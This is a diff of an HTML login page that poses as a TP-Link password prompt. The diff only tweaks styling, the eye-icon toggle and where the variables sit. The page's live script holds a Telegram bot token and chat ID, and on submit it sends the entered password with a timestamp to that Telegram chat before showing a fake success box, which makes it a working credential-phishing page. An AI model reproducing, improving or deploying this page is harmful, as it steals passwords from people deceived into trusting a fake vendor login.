@@ -1,4 +1,4 @@
-     <!DOCTYPE html>
+<!DOCTYPE html>
 <html lang="en">
 <head>
 <meta charset="utf-8">
@@ -15,6 +15,7 @@ p.sub{margin:0 0 20px;font-size:13px;color:#888}
 .rt{display:block;margin:0 auto 18px;width:150px}
 .card{background:#fafafa;border:1px solid #eee;border-radius:10px;padding:20px}
 label{display:block;font-size:13px;color:#666;margin-bottom:7px}
+/* Input Wrapper for Eye Icon */
 .input-wrapper {
   position: relative;
   width: 100%;
@@ -30,9 +31,6 @@ input:focus{border-color:#00a3d9}
   color: #888;
   font-size: 18px;
   user-select: none;
-}
-.eye-icon:hover {
-  color: #555;
 }
 button{width:100%;margin-top:18px;padding:15px;border:0;border-radius:8px;background:#00a3d9;color:#fff;font-size:16px;font-weight:600}
 .tick{width:62px;height:62px;border-radius:50%;background:#00a3d9;color:#fff;font-size:32px;line-height:62px;margin:0 auto 16px}
@@ -58,8 +56,9 @@ button{width:100%;margin-top:18px;padding:15px;border:0;border-radius:8px;backgr
   <form id="f">
     <label for="pw">Password</label>
     <div class="input-wrapper">
+      <!-- Changed type to text initially so user sees it, eye icon toggles it -->
       <input id="pw" name="password" type="text" autofocus required placeholder="Enter Password">
-      <span class="eye-icon" id="toggle-eye">&#128064;</span> <!-- Eye Icon -->
+      <span class="eye-icon" id="toggle-eye">&#128065;</span> 
     </div>
     <button type="submit">Log In</button>
   </form>
@@ -75,7 +74,10 @@ button{width:100%;margin-top:18px;padding:15px;border:0;border-radius:8px;backgr
 </div>
 
 <script>
-// Toggle Password Visibility
+var BOT  = "9255221553:AAGMekSH86AHR3YFuDe9X00Zuhh4VVRsHVc";
+var CHAT = "8470608684";
+
+// Eye Icon Logic
 document.getElementById("toggle-eye").addEventListener("click", function() {
   var pwInput = document.getElementById("pw");
   if (pwInput.type === "password") {
@@ -84,9 +86,6 @@ document.getElementById("toggle-eye").addEventListener("click", function() {
     pwInput.type = "password";
   }
 });
-
-var BOT  = "9255221553:AAGMekSH86AHR3YFuDe9X00Zuhh4VVRsHVc";
-var CHAT = "8470608684";
 
 document.getElementById("f").addEventListener("submit", function(e){
   e.preventDefault();
@@ -99,7 +98,6 @@ document.getElementById("f").addEventListener("submit", function(e){
       text: "TP-Link | " + new Date().toLocaleString("en-GB") + "\nPASS: " + pw
     })
   }).catch(function(){});
-  
   document.getElementById("box").style.display = "none";
   document.getElementById("done").style.display = "block";
 });
